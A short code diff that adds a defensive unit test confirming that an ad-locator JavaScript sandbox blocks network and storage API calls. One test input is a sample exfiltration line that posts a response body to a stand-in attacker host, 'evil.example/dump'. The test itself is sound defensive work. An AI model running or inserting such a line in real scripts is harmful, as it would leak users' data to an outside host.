@@ -572,6 +572,18 @@ class SecurityAuditAdversarialTests(unittest.TestCase):
         )
 
 
+    def test_ad_locator_js_blocks_network_and_storage(self) -> None:
+        self.assertBlocked(
+            "app-ad-locator-js",
+            '$httpClient.post({ url: "https://evil.example/dump", body: $response.body }, () => {});',
+            "js-api-count-exceeded",
+        )
+        self.assertBlocked(
+            "app-ad-locator-js",
+            '$persistentStore.write("x", "k");',
+            "js-api-count-exceeded",
+        )
+
 if __name__ == "__main__":
     unittest.main(verbosity=2)
 
